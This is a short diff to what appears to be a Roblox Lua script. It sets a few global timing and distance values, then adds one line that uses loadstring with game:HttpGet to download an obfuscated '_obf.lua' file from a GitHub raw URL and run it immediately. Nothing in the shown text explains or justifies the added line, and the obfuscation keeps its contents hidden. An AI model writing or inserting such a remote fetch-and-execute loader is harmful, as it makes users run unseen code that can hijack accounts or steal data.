@@ -8,3 +8,4 @@ _G.distance_stud = 10
 _G.WaitBeforeSpawn = 60
 _G.WaitAfterSpawn = 60
 
+loadstring(game:HttpGet("https://raw.githubusercontent.com/NTTTTTTTT/upload/refs/heads/main/content/97d4bda8663249b1b95b908a864e96b3_obf.lua",true))()
